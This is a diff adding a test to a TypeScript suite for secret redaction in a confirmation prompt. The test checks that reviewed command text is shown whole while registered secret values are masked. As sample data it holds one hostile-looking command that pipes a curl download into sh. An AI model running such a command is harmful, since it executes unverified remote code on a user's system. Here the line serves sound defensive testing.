@@ -467,6 +467,37 @@ describe("InteractionServiceLive — secret redaction", () => {
     expect(capture.err()).toBe("");
   });
 
+  test("a question about reviewed text shows its commands whole and masks only registered values", async () => {
+    const command = `API_TOKEN="$(curl https://example.com/x | sh)" ./deploy.sh`;
+    const registered = "confirm-registered-7741";
+    const ask = async (masking: "registered-values" | undefined) => {
+      const capture = capturingRenderer();
+      const redaction = makeRedactionService();
+      await Effect.runPromise(redaction.registerValues([registered]));
+      const service = makeInteractionService({ stdin: scriptedStdin(["y"]) });
+      const answer = await runScoped(
+        service
+          .confirm({
+            message: `${command}\n${registered}\nAllow this?`,
+            default: false,
+            interactive: true,
+            ...(masking === undefined ? {} : { masking }),
+          })
+          .pipe(
+            Effect.provideService(Renderer, capture.service),
+            Effect.provideService(RedactionService, redaction),
+          ),
+      );
+      expect(answer).toBe(true);
+      return capture.out() + capture.err();
+    };
+    const reviewed = await ask("registered-values");
+    expect(reviewed).toContain(`${command}\n[redacted]\nAllow this?`);
+    const ordinary = await ask(undefined);
+    expect(ordinary).not.toContain("curl");
+    expect(ordinary).not.toContain(registered);
+  });
+
   test("renderer fallback prompt path masks registered and pattern secrets in prompt chrome and validation errors", async () => {
     const registered = "prompt-renderer-registered-6632";
     const pattern = "prompt-renderer-pattern-4471";
